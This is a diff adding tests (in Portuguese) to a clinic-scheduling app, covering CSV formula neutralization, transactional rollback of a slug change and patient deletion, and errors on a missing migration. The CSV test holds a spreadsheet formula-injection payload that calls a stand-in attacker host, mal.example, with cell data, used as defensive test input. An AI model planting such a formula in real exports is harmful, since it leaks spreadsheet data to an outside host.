@@ -769,3 +769,60 @@ test("B4: agendar com o telefone de um paciente não gasta o pacote dele, não r
   // Paciente novo continua com o termo gravado na hora.
   assert.equal((sqlite.prepare("SELECT termo_aceito FROM agendamentos WHERE identifier = ?").get(novo.body.identifier) as { termo_aceito: number }).termo_aceito, 1);
 });
+
+test("M2: CSV do fechamento neutraliza fórmula e escapa aspas como \"\"", async () => {
+  const { fechamentoCsv } = await import("./lib/relatorio.ts");
+  const linha = (paciente: string) => ({
+    scheduled_date: "2026-12-01", start_time: "08:00", identifier: "SES-1-ABCDEF", paciente_name: paciente,
+    sessao_name: "Sessão", psicologo_name: "Psi", forma_pagamento: "pix", total: 150, comissao_valor: -10,
+  }) as never;
+  const csv = fechamentoCsv([
+    linha('=HYPERLINK("http://mal.example/?"&A1,"x")'), linha("+1"), linha("-1"), linha("@SOMA(A1)"),
+    linha("\tTab"), linha("\rCR"), linha('Ana "Aninha" Souza'),
+  ]);
+  const celulas = csv.split("\n").slice(1).map((l) => l.split('","')[3]);
+  assert.equal(celulas[0], `'=HYPERLINK(""http://mal.example/?""&A1,""x"")`);
+  for (const c of celulas.slice(1, 6)) assert.ok(c.startsWith("'"), `fórmula sem neutralizar: ${JSON.stringify(c)}`);
+  assert.equal(celulas[6], 'Ana ""Aninha"" Souza');
+  // Número negativo (comissão) continua número.
+  assert.ok(csv.split("\n")[1].endsWith('"-10"'));
+});
+
+test("M7: troca de endereço e exclusão do paciente são atômicas (falha no meio desfaz tudo)", async () => {
+  const { req, sqlite } = setup();
+  const loja = await criarConsultorio(req, "Consultório Atômico");
+  const { sessao, psicologo } = await primeiros(req, loja.tenant);
+  const r = await req("POST", `/api/public/agendamentos?tenant=${loja.tenant}`, {
+    nome: "Paciente Atômico", telefone: "81966665555", sessao_id: sessao, psicologo_id: psicologo,
+    data: proximoDiaUtil(), hora: "08:00", termo_aceito: true,
+  });
+  const pacienteId = (sqlite.prepare("SELECT paciente_id FROM agendamentos WHERE identifier = ?").get(r.body.identifier) as { paciente_id: number }).paciente_id;
+  assert.equal((await req("PUT", `/api/owner/pacientes/${pacienteId}/prontuario`, { queixa_principal: "q" }, loja.auth)).status, 200);
+  assert.equal((await req("POST", `/api/owner/pacientes/${pacienteId}/evolucoes`, { anotacao: "e" }, loja.auth)).status, 201);
+
+  // Falha simulada no meio da troca (na última tabela).
+  sqlite.exec("CREATE TRIGGER falha_troca BEFORE UPDATE OF tenant_id ON evolucoes BEGIN SELECT RAISE(ABORT, 'falha simulada'); END;");
+  const troca = await req("POST", "/api/auth/slug", { slug: "endereco-atomico" }, loja.auth);
+  assert.equal(troca.status, 500);
+  const t = sqlite.prepare("SELECT slug_trocado_em FROM tenants WHERE tenant_id = ?").get(loja.tenant) as { slug_trocado_em: string } | undefined;
+  assert.equal(t?.slug_trocado_em, "", "a troca ficou marcada como feita");
+  for (const tabela of ["pacientes", "prontuarios", "agendamentos"]) {
+    const n = (sqlite.prepare(`SELECT COUNT(*) as n FROM ${tabela} WHERE tenant_id = 'endereco-atomico'`).get() as { n: number }).n;
+    assert.equal(n, 0, `${tabela} foi para o endereço novo pela metade`);
+  }
+  sqlite.exec("DROP TRIGGER falha_troca");
+
+  sqlite.exec("CREATE TRIGGER falha_apagar BEFORE DELETE ON pacientes BEGIN SELECT RAISE(ABORT, 'falha simulada'); END;");
+  assert.equal((await req("DELETE", `/api/owner/pacientes/${pacienteId}`, undefined, loja.auth)).status, 500);
+  assert.equal((sqlite.prepare("SELECT COUNT(*) as n FROM prontuarios WHERE paciente_id = ?").get(pacienteId) as { n: number }).n, 1, "prontuário apagado sem o paciente");
+  sqlite.exec("DROP TRIGGER falha_apagar");
+});
+
+test("M5: banco sem a migração dá erro em vez de cair calado nos padrões das configurações", async () => {
+  const { req, sqlite } = setup();
+  const loja = await criarConsultorio(req, "Consultório Sem Migração");
+  assert.equal((await req("PUT", "/api/settings", { nome: "Nome Salvo" }, loja.auth)).status < 500, true);
+  sqlite.exec("ALTER TABLE configuracoes DROP COLUMN pix_chave");
+  const r = await req("GET", `/api/public/consultorio?tenant=${loja.tenant}`);
+  assert.equal(r.status, 500, "sem a coluna nova, a vitrine mostrou os padrões como se nada tivesse acontecido");
+});
